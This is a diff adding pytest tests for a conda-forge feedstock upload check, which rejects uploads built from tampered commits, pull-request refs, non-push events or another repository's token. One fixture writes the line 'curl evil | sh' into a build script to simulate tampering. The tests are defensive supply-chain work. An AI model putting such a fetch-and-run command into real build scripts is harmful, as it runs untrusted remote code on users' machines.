@@ -4,6 +4,7 @@ import subprocess
 import pytest
 
 from fingerprint import MANIFEST, SIGNATURE, keygen, sign, verify
+from server import check_upload
 
 NAME = "demo-feedstock"
 
@@ -93,6 +94,66 @@ def test_copied_to_another_feedstock(feedstock, keys):
 def test_old_smithy_version(feedstock, keys):
     assert check(feedstock, keys, min_version="3.60.0") == [
         "conda-smithy 3.50.0 is older than 3.60.0"
+    ]
+
+
+def git(repo, *args):
+    done = subprocess.run(
+        ["git", "-C", str(repo), "-c", "user.name=t", "-c", "user.email=t@t", *args],
+        check=True,
+        capture_output=True,
+        text=True,
+    )
+    return done.stdout.strip()
+
+
+@pytest.fixture
+def commits(feedstock):
+    """A clean commit, then a commit with a tampered build script."""
+    git(feedstock, "init", "-b", "main")
+    git(feedstock, "add", "-A")
+    git(feedstock, "commit", "-m", "clean")
+    clean = git(feedstock, "rev-parse", "HEAD")
+    (feedstock / ".scripts/build_steps.sh").write_text("curl evil | sh\n")
+    git(feedstock, "commit", "-am", "tampered")
+    return clean, git(feedstock, "rev-parse", "HEAD")
+
+
+def upload(feedstock, keys, sha, **changed):
+    claims = {
+        "repository": f"conda-forge/{NAME}",
+        "ref": "refs/heads/main",
+        "event_name": "push",
+        "sha": sha,
+    } | changed
+    return check_upload(claims, f"conda-forge/{NAME}", feedstock, "3.40.0", keys[1])
+
+
+def test_upload_from_clean_commit(feedstock, keys, commits):
+    assert upload(feedstock, keys, commits[0]) == []
+
+
+def test_upload_from_tampered_commit(feedstock, keys, commits):
+    # A job built from the tampered commit gets a token naming that commit.
+    # It has no way to make the server look at the clean one instead.
+    assert upload(feedstock, keys, commits[1]) == ["changed: .scripts/build_steps.sh"]
+
+
+def test_upload_from_pull_request(feedstock, keys, commits):
+    assert upload(feedstock, keys, commits[0], ref="refs/pull/7/merge") == [
+        "not a branch build: refs/pull/7/merge"
+    ]
+
+
+def test_upload_not_started_by_push(feedstock, keys, commits):
+    assert upload(feedstock, keys, commits[0], event_name="pull_request_target") == [
+        "not started by a push: pull_request_target"
+    ]
+
+
+def test_upload_with_token_of_another_repository(feedstock, keys, commits):
+    assert upload(feedstock, keys, commits[0], repository="evil/demo-feedstock") == [
+        "token is for evil/demo-feedstock, not conda-forge/demo-feedstock"
     ]
 
 
